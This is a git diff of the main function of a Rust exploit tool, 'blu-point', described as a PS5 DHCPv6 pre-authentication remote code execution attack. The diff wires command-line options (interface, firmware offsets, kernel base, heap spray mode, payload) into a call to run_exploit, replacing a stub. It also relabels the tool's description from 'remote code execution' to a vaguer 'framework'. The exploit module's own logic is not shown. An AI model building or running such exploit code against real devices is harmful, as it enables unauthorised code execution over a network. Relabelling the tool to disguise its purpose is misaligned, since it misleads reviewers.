@@ -1,12 +1,13 @@
-use anyhow::{bail, Context, Result};
+use anyhow::{Context, Result};
 use clap::Parser;
 use tracing::{info, warn};
 
+use blu_point::exploit::{ExploitConfig, run_exploit};
 use blu_point::firmware::{Firmware, FirmwareVersion};
 
 #[derive(Parser)]
 #[command(name = "blu-point")]
-#[command(about = "PS5 DHCPv6 pre-authentication remote code execution")]
+#[command(about = "PS5 DHCPv6 framework")]
 struct Cli {
     #[arg(long, default_value = "eth0", help = "Network interface name")]
     iface: String,
@@ -72,6 +73,11 @@ fn main() -> Result<()> {
     let fw = Firmware::new(fw_version)
         .with_context(|| format!("No offsets for firmware {fw_version}"))?;
 
+    let kernel_base = cli.kernel_base.as_deref().map(|s| {
+        let s = s.strip_prefix("0x").unwrap_or(s);
+        u64::from_str_radix(s, 16).expect("Invalid kernel base hex value")
+    });
+
     info!("PS5 DHCPv6 Pre-Auth RCE");
     info!("Firmware {} | payload: {}", fw.version, cli.payload);
 
@@ -79,6 +85,18 @@ fn main() -> Result<()> {
         warn!("Dry-run mode: will stop after GOT leak");
     }
 
-    // TODO: implement exploit orchestration
-    bail!("Exploit engine not yet implemented — scaffolding only");
+    let config = ExploitConfig {
+        iface: cli.iface,
+        ifindex: cli.ifindex,
+        firmware: fw,
+        ra_interval: cli.ra_interval,
+        dry_run: cli.dry_run,
+        kernel_base,
+        payload: cli.payload,
+        verbose: cli.verbose,
+        spray_mode: cli.spray_mode,
+        forever: cli.forever,
+    };
+
+    run_exploit(&config)
 }
